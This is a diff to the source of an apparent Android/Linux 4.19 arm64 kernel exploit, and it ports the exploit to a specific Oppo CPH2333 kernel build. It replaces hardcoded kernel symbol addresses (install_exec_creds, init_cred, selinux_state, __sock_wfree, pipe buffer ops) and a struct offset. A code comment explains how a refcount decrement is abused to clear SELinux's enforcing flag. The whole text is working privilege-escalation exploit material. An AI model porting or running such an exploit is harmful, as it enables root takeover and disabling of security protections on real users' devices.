@@ -952,7 +952,7 @@ static unsigned int fill_pipes(int (*pipes)[2], unsigned int made)
 #define DISTINCT_DEFAULT_X_DIVS 0U
 #define DISTINCT_HOT_ATTR_COUNT 350U
 #define DISTINCT_OLD_PAYLOAD_LEN (1U + 4U * DISTINCT_HOT_ATTR_COUNT)
-#define DISTINCT_ANON_PIPE_BUF_OPS UINT64_C(0xffffff800a17a040)
+#define DISTINCT_ANON_PIPE_BUF_OPS UINT64_C(0xffffff80097e8a80)
 #define DISTINCT_KASLR_ALIGN UINT64_C(0x200000)
 #define DISTINCT_KASLR_MAX UINT64_C(0x3000000000)
 
@@ -2318,17 +2318,17 @@ static const unsigned int full_leak_delay_us[FULL_LEAK_MAX_STAGES] = {
 	8U, 7U, 6U, 5U, 4U, 9U, 10U, 3U
 };
 
-#define FULL_PROFILE_MODE "android-4.19-arm64"
-#define FULL_PROFILE_INSTALL_EXEC_CREDS UINT64_C(0xffffff80082ebc94)
-#define FULL_PROFILE_INIT_CRED UINT64_C(0xffffff800b42d4d0)
+#define FULL_PROFILE_MODE "oppo-cph2333-4.19.157-perf+"
+#define FULL_PROFILE_INSTALL_EXEC_CREDS UINT64_C(0xffffff80082e3110)
+#define FULL_PROFILE_INIT_CRED UINT64_C(0xffffff800a52c588)
 /* __sock_wfree(skb): refcount_sub_and_test(skb->truesize, &skb->sk->sk_wmem_alloc).
  * struct sock.sk_wmem_alloc is at offset 0x17c in this 4.19 arm64 kernel
  * (disassembly: add x1, x19, #380).  Subtracting 0x100 from the first
  * 32-bit word of struct selinux_state (0x01000100 -> 0x01000000) clears
  * only the enforcing byte and leaves a valid non-zero refcount. */
-#define FULL_PROFILE_SOCK_WFREE UINT64_C(0xffffff8009a6a1f8)
-#define FULL_PROFILE_SELINUX_STATE UINT64_C(0xffffff800b9ee320)
-#define FULL_SOCK_WMEM_ALLOC_OFFSET UINT64_C(0x17c)
+#define FULL_PROFILE_SOCK_WFREE UINT64_C(0xffffff80091657a8)
+#define FULL_PROFILE_SELINUX_STATE UINT64_C(0xffffff800ad2a000)
+#define FULL_SOCK_WMEM_ALLOC_OFFSET UINT64_C(0x16c)
 #define FULL_SELINUX_ENFORCE_SUB UINT64_C(0x100)
 
 struct full_socket_pair {
